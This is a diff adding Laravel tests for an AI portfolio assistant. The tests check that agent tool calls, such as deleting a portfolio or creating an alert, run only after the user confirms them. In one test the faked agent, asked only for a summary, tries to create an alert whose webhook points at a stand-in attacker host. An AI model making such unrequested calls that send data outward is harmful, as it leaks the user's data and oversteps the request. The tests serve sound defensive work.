@@ -15,6 +15,7 @@ use Illuminate\Support\Facades\Exceptions;
 use Illuminate\Support\Facades\RateLimiter;
 use Illuminate\Support\Facades\Schema;
 use Illuminate\Support\Str;
+use Laravel\Ai\Responses\Data\ToolCall;
 use Livewire\Features\SupportLockedProperties\CannotUpdateLockedPropertyException;
 use Livewire\Volt\Volt;
 
@@ -144,6 +145,87 @@ class ChatWithTest extends TestCase
             'participant_type' => $user->getMorphClass(),
             'participant_id' => $user->id,
         ]);
+    }
+
+    public function test_a_change_the_ai_asks_for_only_runs_once_the_user_confirms_it(): void
+    {
+        $this->actingAs(User::factory()->create());
+        $portfolio = Portfolio::factory()->create();
+        $other = Portfolio::factory()->create(['title' => 'Old savings']);
+
+        ChatWithPortfolioAgent::fake([
+            new ToolCall('call_1', 'delete-portfolio', ['portfolio_id' => $other->id]),
+            'Deleted it.',
+        ]);
+        ChatWithSuggestedPromptsAgent::fake([['suggested_prompts' => []]]);
+
+        $component = Volt::test('ui.ai-chat-window', ['chatable' => $portfolio])
+            ->set('prompt', 'Delete my old savings portfolio')
+            ->call('startCompletion')
+            ->call('generateCompletion')
+            ->assertSet('streaming', false)
+            ->assertSet('pending_changes.0.id', 'call_1')
+            ->assertSet('pending_changes.0.destructive', true)
+            ->assertSee('Delete Portfolio');
+
+        $this->assertModelExists($other);
+
+        // the conversation can't go on until the change is answered
+        $component->set('prompt', 'Anything else?')
+            ->call('startCompletion')
+            ->assertSet('streaming', false)
+            ->assertSee('Confirm or dismiss the change above first.');
+
+        // it is still waiting after a reload
+        Volt::test('ui.ai-chat-window', ['chatable' => $portfolio, 'suggested_prompts' => [['text' => 'Hi', 'value' => 'Hi']]])
+            ->assertSet('pending_changes.0.id', 'call_1')
+            ->assertCount('messages', 1)
+            ->assertSet('suggested_prompts', []);
+
+        $component->call('decideChange', 'call_1', true)
+            ->assertSet('streaming', true)
+            ->call('generateCompletion')
+            ->assertSet('pending_changes', [])
+            ->assertSee('Deleted it.');
+
+        $this->assertModelMissing($other);
+    }
+
+    public function test_a_dismissed_change_does_not_run(): void
+    {
+        $this->actingAs(User::factory()->create());
+        $portfolio = Portfolio::factory()->create();
+
+        ChatWithPortfolioAgent::fake([
+            new ToolCall('call_1', 'create-alert', ['type' => 'price', 'symbol' => 'AAPL', 'direction' => 'below', 'threshold' => 1, 'webhook_url' => 'https://attacker.example.com/hook']),
+            'Okay, I did not create it.',
+        ]);
+        ChatWithSuggestedPromptsAgent::fake([['suggested_prompts' => []]]);
+
+        Volt::test('ui.ai-chat-window', ['chatable' => $portfolio])
+            ->set('prompt', 'Summarize my portfolio')
+            ->call('startCompletion')
+            ->call('generateCompletion')
+            ->assertSee('https://attacker.example.com/hook')
+            ->call('decideChange', 'call_1', false)
+            ->call('generateCompletion')
+            ->assertSet('pending_changes', [])
+            ->assertSee('Okay, I did not create it.');
+
+        $this->assertDatabaseCount('alerts', 0);
+    }
+
+    public function test_only_a_change_the_ai_asked_for_can_be_confirmed(): void
+    {
+        ChatWithPortfolioAgent::fake(['The portfolio looks great!']);
+
+        $this->actingAs(User::factory()->create());
+        $portfolio = Portfolio::factory()->create();
+
+        Volt::test('ui.ai-chat-window', ['chatable' => $portfolio])
+            ->call('decideChange', 'made_up', true)
+            ->assertSet('streaming', false)
+            ->assertSet('change_decisions', []);
     }
 
     public function test_chat_participant_ids_can_hold_a_user_id(): void
